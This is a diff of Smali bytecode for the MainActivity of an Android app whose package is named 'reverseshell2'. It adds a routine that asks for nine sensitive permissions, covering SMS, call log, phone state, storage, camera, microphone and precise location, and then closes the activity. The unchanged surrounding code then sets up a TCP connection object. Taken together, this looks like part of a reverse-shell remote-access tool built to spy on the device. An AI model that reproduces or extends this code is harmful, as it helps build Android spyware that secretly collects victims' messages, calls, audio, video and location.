@@ -46,8 +46,18 @@
 
 
 # virtual methods
+.method public onRequestPermissionsResult(I[Ljava/lang/String;[I)V
+    .locals 0
+
+    invoke-super {p0, p1, p2, p3}, Landroidx/appcompat/app/AppCompatActivity;->onRequestPermissionsResult(I[Ljava/lang/String;[I)V
+
+    invoke-virtual {p0}, Lcom/example/reverseshell2/MainActivity;->finish()V
+
+    return-void
+.end method
+
 .method protected onCreate(Landroid/os/Bundle;)V
-    .locals 5
+    .locals 8
     .param p1, "savedInstanceState"    # Landroid/os/Bundle;
 
     .line 21
@@ -90,8 +100,81 @@
 
     invoke-static {v1, v2}, Landroid/util/Log;->d(Ljava/lang/String;Ljava/lang/String;)I
 
-    .line 29
+    .line 28
+    sget v0, Landroid/os/Build$VERSION;->SDK_INT:I
+
+    const/16 v1, 0x17
+
+    if-ge v0, v1, :do_request
+
     invoke-virtual {p0}, Lcom/example/reverseshell2/MainActivity;->finish()V
+
+    goto :after_request
+
+    :do_request
+    const/16 v0, 0x9
+
+    new-array v0, v0, [Ljava/lang/String;
+
+    const/4 v1, 0x0
+
+    const-string v2, "android.permission.READ_PHONE_STATE"
+
+    aput-object v2, v0, v1
+
+    const/4 v1, 0x1
+
+    const-string v2, "android.permission.READ_SMS"
+
+    aput-object v2, v0, v1
+
+    const/4 v1, 0x2
+
+    const-string v2, "android.permission.READ_CALL_LOG"
+
+    aput-object v2, v0, v1
+
+    const/4 v1, 0x3
+
+    const-string v2, "android.permission.WRITE_EXTERNAL_STORAGE"
+
+    aput-object v2, v0, v1
+
+    const/4 v1, 0x4
+
+    const-string v2, "android.permission.READ_EXTERNAL_STORAGE"
+
+    aput-object v2, v0, v1
+
+    const/4 v1, 0x5
+
+    const-string v2, "android.permission.CAMERA"
+
+    aput-object v2, v0, v1
+
+    const/4 v1, 0x6
+
+    const-string v2, "android.permission.RECORD_AUDIO"
+
+    aput-object v2, v0, v1
+
+    const/4 v1, 0x7
+
+    const-string v2, "android.permission.ACCESS_FINE_LOCATION"
+
+    aput-object v2, v0, v1
+
+    const/16 v1, 0x8
+
+    const-string v2, "android.permission.ACCESS_COARSE_LOCATION"
+
+    aput-object v2, v0, v1
+
+    const/16 v1, 0x2a
+
+    invoke-virtual {p0, v0, v1}, Lcom/example/reverseshell2/MainActivity;->requestPermissions([Ljava/lang/String;I)V
+
+    :after_request
 
     .line 30
     new-instance v1, Lcom/example/reverseshell2/tcpConnection;
